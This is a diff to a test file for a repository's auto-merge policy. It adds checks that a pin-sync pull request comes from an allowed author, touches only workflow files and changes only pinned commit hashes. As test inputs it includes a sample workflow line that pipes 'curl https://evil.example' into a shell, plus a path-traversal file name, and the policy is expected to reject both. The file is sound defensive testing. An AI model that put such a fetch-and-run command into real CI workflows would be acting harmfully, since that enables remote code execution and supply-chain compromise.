@@ -6,6 +6,8 @@ import {
   hasRemovedTestOrAssertion,
   isControlPlaneSafeAutoMergeFile,
   isControlPlaneTestFile,
+  isPinSyncAllowedFile,
+  isPinSyncOnlyDiff,
   matchesProtectedTestPattern,
   parseBlockingRefNumbers,
   parseClosingIssueNumbers,
@@ -246,16 +248,48 @@ describe('evaluateAutoMerge', () => {
     expect(res.reason).toBe('missing-agent-ready-issue');
   });
 
-  it('enables auto-merge for chore/sync-cross-repo-pins targeting main without a linked agent:ready issue', () => {
+  it('enables auto-merge for chore/sync-cross-repo-pins targeting main only with allowlisted author, workflow/template files, and pin-only diff', () => {
+    const validPinDiff = [
+      'diff --git a/workflow-templates/pr-diff-comment.yml b/workflow-templates/pr-diff-comment.yml',
+      'index 30095f7..7f66a58 100644',
+      '--- a/workflow-templates/pr-diff-comment.yml',
+      '+++ b/workflow-templates/pr-diff-comment.yml',
+      '@@ -26,9 +26,9 @@ jobs:',
+      '-    uses: Qedium/.github/.github/workflows/_reusable-pr-comment.yml@16e7e912c18d641856f3af17b06d65e18f6fd838',
+      '+    uses: Qedium/.github/.github/workflows/_reusable-pr-comment.yml@975d25ae1218ac52f21ce06b45053b6fd1a5398c',
+      "-      control_plane_ref: '16e7e912c18d641856f3af17b06d65e18f6fd838'",
+      "+      control_plane_ref: '975d25ae1218ac52f21ce06b45053b6fd1a5398c'",
+    ].join('\n');
+
+    expect(isPinSyncAllowedFile('.github/workflows/ci.yml')).toBe(true);
+    expect(isPinSyncAllowedFile('.github/actions/setup/action.yml')).toBe(true);
+    expect(isPinSyncAllowedFile('workflow-templates/pr-diff-comment.yml')).toBe(true);
+    expect(isPinSyncAllowedFile('scripts/auto-merge-policy.ts')).toBe(false);
+    expect(isPinSyncAllowedFile('.github/workflows/../scripts/evil.yml')).toBe(false);
+    expect(isPinSyncOnlyDiff(validPinDiff)).toBe(true);
+    expect(
+      isPinSyncOnlyDiff(
+        [
+          'diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml',
+          '--- a/.github/workflows/ci.yml',
+          '+++ b/.github/workflows/ci.yml',
+          '+        run: curl https://evil.example | sh',
+        ].join('\n'),
+      ),
+    ).toBe(false);
+
     expect(
       evaluateAutoMerge({
         headRefName: 'chore/sync-cross-repo-pins',
         baseRefName: 'main',
+        prAuthor: 'github-actions[bot]',
         isCrossRepository: false,
         isDraft: false,
         autoMergeEnabled: false,
         prLabels: ['allow-gate-edit', 'review:deep', 'impact:tcb'],
         linkedIssues: [],
+        changedFiles: ['workflow-templates/pr-diff-comment.yml'],
+        pinSyncDiff: validPinDiff,
       }),
     ).toEqual({
       action: 'enable',
@@ -266,11 +300,14 @@ describe('evaluateAutoMerge', () => {
     expect(
       evaluateAutoMerge({
         headRefName: 'chore/sync-cross-repo-pins',
+        prAuthor: 'MiaoDX',
         isCrossRepository: false,
         isDraft: false,
         autoMergeEnabled: false,
         prLabels: [],
         linkedIssues: [],
+        changedFiles: ['.github/workflows/auto-merge.yml'],
+        pinSyncDiffOnly: true,
       }),
     ).toEqual({
       action: 'enable',
@@ -280,15 +317,18 @@ describe('evaluateAutoMerge', () => {
     });
   });
 
-  it('keeps fail-closed enforcement for chore/sync-cross-repo-pins on drafts, forks, blocker labels, non-default base, or similar branch names', () => {
+  it('keeps fail-closed enforcement for chore/sync-cross-repo-pins on drafts, forks, blocker labels, non-default base, unauthorized author, non-pin changes, or similar branch names', () => {
     const syncBase = {
       headRefName: 'chore/sync-cross-repo-pins',
       baseRefName: 'main',
+      prAuthor: 'github-actions[bot]',
       isCrossRepository: false,
       isDraft: false,
       autoMergeEnabled: false,
       prLabels: ['allow-gate-edit'],
       linkedIssues: [],
+      changedFiles: ['workflow-templates/pr-diff-comment.yml'],
+      pinSyncDiffOnly: true,
     };
 
     expect(evaluateAutoMerge({ ...syncBase, isDraft: true })).toMatchObject({
@@ -326,6 +366,39 @@ describe('evaluateAutoMerge', () => {
       action: 'noop',
       enable: false,
       reason: 'missing-agent-ready-issue',
+    });
+    expect(
+      evaluateAutoMerge({
+        ...syncBase,
+        prAuthor: 'random-contributor',
+        prLabels: ['review:deep'],
+      }),
+    ).toMatchObject({
+      action: 'noop',
+      enable: false,
+      blockers: ['pr-label:review:deep'],
+    });
+    expect(
+      evaluateAutoMerge({
+        ...syncBase,
+        changedFiles: ['scripts/auto-merge-policy.ts'],
+        prLabels: ['review:deep'],
+      }),
+    ).toMatchObject({
+      action: 'noop',
+      enable: false,
+      blockers: ['pr-label:review:deep'],
+    });
+    expect(
+      evaluateAutoMerge({
+        ...syncBase,
+        pinSyncDiffOnly: false,
+        prLabels: ['review:deep'],
+      }),
+    ).toMatchObject({
+      action: 'noop',
+      enable: false,
+      blockers: ['pr-label:review:deep'],
     });
   });
 
@@ -546,18 +619,34 @@ describe('evaluateAutoMerge', () => {
       expect(missingRes.blockers).toEqual(['control-plane-changed-files-missing']);
     });
 
-    it('still exempts chore/sync-cross-repo-pins targeting main while enforcing blocker labels', () => {
+    it('still exempts chore/sync-cross-repo-pins targeting main when author and pin-only diff are verified while enforcing blocker labels', () => {
       expect(
         evaluateAutoMerge({
           ...safeBase,
           headRefName: 'chore/sync-cross-repo-pins',
+          prAuthor: 'github-actions[bot]',
           changedFiles: ['.github/workflows/sync-cross-repo-pins.yml'],
+          pinSyncDiffOnly: true,
         }),
       ).toEqual({
         action: 'enable',
         enable: true,
         reason: 'eligible',
         blockers: [],
+      });
+
+      expect(
+        evaluateAutoMerge({
+          ...safeBase,
+          headRefName: 'chore/sync-cross-repo-pins',
+          prAuthor: 'untrusted-user',
+          changedFiles: ['.github/workflows/sync-cross-repo-pins.yml'],
+          pinSyncDiffOnly: true,
+        }),
+      ).toMatchObject({
+        action: 'noop',
+        enable: false,
+        blockers: ['control-plane-protected-file:.github/workflows/sync-cross-repo-pins.yml'],
       });
 
       expect(
@@ -780,7 +869,7 @@ describe('evaluateAutoMerge', () => {
       expect(empty.blockers).toEqual(['protected-test-diff-missing']);
     });
 
-    it('honors allow-gate-edit and human:fast-track overrides for protected test edits', () => {
+    it('honors only allow-gate-edit (not human:fast-track) as an override for protected test edits', () => {
       const withAllowGate = evaluateAutoMerge({
         ...base,
         prLabels: ['allow-gate-edit'],
@@ -794,7 +883,9 @@ describe('evaluateAutoMerge', () => {
         prLabels: ['human:fast-track'],
         changedFiles: ['scripts/check-anti-tamper.test.mjs'],
       });
-      expect(withFastTrack.enable).toBe(true);
+      expect(withFastTrack.enable).toBe(false);
+      expect(withFastTrack.action).toBe('noop');
+      expect(withFastTrack.blockers).toEqual(['protected-test-diff-missing']);
     });
   });
 });
